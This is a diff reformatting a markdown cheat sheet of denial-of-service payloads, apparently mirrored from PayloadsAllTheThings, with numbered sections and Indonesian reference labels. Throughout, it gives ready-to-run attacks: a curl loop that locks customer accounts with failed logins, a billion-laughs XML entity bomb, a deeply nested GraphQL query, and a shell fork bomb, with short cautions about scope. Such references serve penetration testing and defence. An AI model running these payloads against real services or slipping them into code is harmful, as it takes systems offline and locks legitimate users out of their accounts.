@@ -1,38 +1,46 @@
 # Denial of Service
 
-Source page: https://hexbrainai.com/payloads/Denial%20of%20Service
+---
 
-## Overview
+> Kategori: **Network & Infrastructure** · Total Bab: **5** · Sumber: https://hexbrainai.com/payloads/Denial%20of%20Service
+
+---
+
+## 1. Overview
 
 > A Denial of Service (DoS) attack aims to make a service unavailable by overwhelming it with a flood of illegitimate requests or exploiting vulnerabilities in the target's software to crash or degrade performance. In a Distributed Denial of Service (DDoS), attackers use multiple sources (often compromised machines) to perform the attack simultaneously.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Denial%20of%20Service/README.md#denial-of-service
 
-## Methodology
+---
+
+## 2. Methodology
 
 Here are some examples of Denial of Service (DoS) attacks. These examples should serve as a reference for understanding the concept, but any DoS testing should be conducted cautiously, as it can disrupt the target environment and potentially result in loss of access or exposure of sensitive data.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Denial%20of%20Service/README.md#methodology
 
-## Methodology > Locking Customer Accounts
+---
 
-Example of Denial of Service that can occur when testing customer accounts.
-Be very careful as this is most likely
-out-of-scope
-and can have a high impact on the business.
+## 3. Methodology > Locking Customer Accounts
 
-- Multiple attempts on the login page when the account is temporary/indefinitely banned after X bad attempts. ps1 Copy for i in {1..100}; do curl -X POST -d "username=user&password=wrong" <target_login_url>; done
+Example of Denial of Service that can occur when testing customer accounts. Be very careful as this is most likely **out-of-scope** and can have a high impact on the business.
 
-Sources:
+- Multiple attempts on the login page when the account is temporary/indefinitely banned after X bad attempts.
+  ```shell
+  for i in {1..100}; do curl -X POST -d "username=user&password=wrong" <target_login_url>; done
+  ```
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Denial%20of%20Service/README.md#locking-customer-accounts
 
-## Methodology > File Limits on FileSystem
+---
 
-When a process is writing a file on the server, try to reach the maximum number of files allowed by the filesystem format. The system should output a message:
-No space left on device
-when the limit is reached.
+## 4. Methodology > File Limits on FileSystem
+
+When a process is writing a file on the server, try to reach the maximum number of files allowed by the filesystem format. The system should output a message: `No space left on device` when the limit is reached.
 
 | Filesystem | Maximum Inodes |
 | --- | --- |
@@ -45,25 +53,60 @@ when the limit is reached.
 
 An alternative of this technique would be to fill a file used by the application until it reaches the maximum size allowed by the filesystem, for example it can occur on a SQLite database or a log file.
 
-FAT32 has a significant limitation of
-4 GB
-, which is why it's often replaced with exFAT or NTFS for larger files.
+FAT32 has a significant limitation of **4 GB**, which is why it's often replaced with exFAT or NTFS for larger files.
 
 Modern filesystems like BTRFS, ZFS, and XFS support exabyte-scale files, well beyond current storage capacities, making them future-proof for large datasets.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Denial%20of%20Service/README.md#file-limits-on-filesystem
 
-## Methodology > Memory Exhaustion - Technology Related
+---
+
+## 5. Methodology > Memory Exhaustion - Technology Related
 
 Depending on the technology used by the website, an attacker may have the ability to trigger specific functions or paradigm that will consume a huge chunk of memory.
 
-- XML External Entity : Billion laughs attack/XML bomb html / xml 15 lines Copy 1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 <?xml version= "1.0" ?> <!DOCTYPE lolz [ <!ENTITY lol "lol" > <!ELEMENT lolz ( #PCDATA )> <!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;" > <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;" > <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;" > <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;" > <!ENTITY lol5 "&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;" > <!ENTITY lol6 "&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;" > <!ENTITY lol7 "&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;" > <!ENTITY lol8 "&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;" > <!ENTITY lol9 "&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;" > ]> < lolz > &lol9; </ lolz >
-- GraphQL : Deeply-nested GraphQL queries. ps1 13 lines Copy 1 2 3 4 5 6 7 8 9 10 11 12 13 query { repository(owner:"rails", name:"rails") { assignableUsers (first: 100) { nodes { repositories (first: 100) { nodes { } } } } } }
-- Image Resizing : try to send invalid pictures with modified headers, e.g: abnormal size, big number of pixels.
-- SVG handling : SVG file format is based on XML, try the billion laughs attack.
-- Regular Expression : ReDoS
-- Fork Bomb : rapidly creates new processes in a loop, consuming system resources until the machine becomes unresponsive. ps1 Copy :(){ :|:& };:
+- **XML External Entity**: Billion laughs attack/XML bomb
+  ```html
+  <?xml version="1.0"?>
+  <!DOCTYPE lolz [
+  <!ENTITY lol "lol">
+  <!ELEMENT lolz (#PCDATA)>
+  <!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+  <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">
+  <!ENTITY lol5 "&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;">
+  <!ENTITY lol6 "&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;">
+  <!ENTITY lol7 "&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;">
+  <!ENTITY lol8 "&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;">
+  <!ENTITY lol9 "&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;">
+  ]>
+  <lolz>&lol9;</lolz>
+  ```
+- **GraphQL**: Deeply-nested GraphQL queries.
+  ```shell
+  query { 
+      repository(owner:"rails", name:"rails") {
+          assignableUsers (first: 100) {
+              nodes {
+                  repositories (first: 100) {
+                      nodes {
+                          
+                      }
+                  }
+              }
+          }
+      }
+  }
+  ```
+- **Image Resizing**: try to send invalid pictures with modified headers, e.g: abnormal size, big number of pixels.
+- **SVG handling**: SVG file format is based on XML, try the billion laughs attack.
+- **Regular Expression**: ReDoS
+- **Fork Bomb**: rapidly creates new processes in a loop, consuming system resources until the machine becomes unresponsive.
+  ```shell
+  :(){ :|:& };:
+  ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Denial%20of%20Service/README.md#memory-exhaustion---technology-related
